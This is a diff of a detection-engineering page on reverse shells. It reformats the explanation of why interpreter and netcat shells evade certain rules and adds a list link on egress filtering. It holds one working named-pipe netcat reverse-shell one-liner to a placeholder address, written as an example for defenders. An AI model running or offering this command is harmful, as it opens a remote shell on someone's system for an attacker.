@@ -157,7 +157,13 @@ level: high
 
 The last group looks at the shell from the other end. PHP and Python payloads open the socket in the interpreter and then start `sh -i` or `bash -i` with the socket as its input. The attacker can obfuscate the payload text any way they like. The child is still an interactive shell whose parent is an interpreter or a network tool. A Perl one-liner that ends in `exec` escapes this group unless it forks first, because the shell replaces the Perl process and keeps Perl's parent. A web server's PHP process has no reason to start an interactive shell, and neither has `socat` outside a few admin scripts.
 
-The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a named pipe through it instead, as in `mkfifo /tmp/f; nc 203.0.113.10 443 < /tmp/f | sh > /tmp/f`. Neither rule on this page sees that one, because `nc` holds the socket and has no suspicious flag. Pair them with SigmaHQ's [Named Pipe Created Via Mkfifo](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_mkfifo_named_pipe_creation.yml).
+The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a named pipe through it instead:
+
+```bash
+mkfifo /tmp/f; nc 203.0.113.10 443 < /tmp/f | sh > /tmp/f
+```
+
+Neither rule on this page sees that one, because `nc` holds the socket and has no suspicious flag. Pair them with SigmaHQ's [Named Pipe Created Via Mkfifo](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_mkfifo_named_pipe_creation.yml).
 
 > [!TIP] Run it in the lab
 > [The reverse shell test in the lab](https://detection.studio/?lab=reverse-shell) runs four commands in a Linux guest in your browser and grades this rule on the process events built from auditd's `EXECVE` records. Its third step repeats the redirection inside a script, where the running shell opens the socket and you get no command line to match.
@@ -223,7 +229,9 @@ Relay tools take the attacker's address out of the picture. Microsoft's November
 
 ## Prevention and testing
 
-Most servers have a short list of addresses they need to reach. Allow those and drop the rest of the outbound traffic, and a reverse shell has nowhere to connect. The [egress page](https://detection.studio/docs/deeper/egress) covers the system tools that still reach out.
+Most servers have a short list of addresses they need to reach. Allow those and drop the rest of the outbound traffic, and a reverse shell has nowhere to connect.
+
+- [Network egress](https://detection.studio/docs/deeper/egress): The system tools that still reach out.
 
 To test, send a shell to an address with no host behind it. `timeout` ends it after three seconds.
 
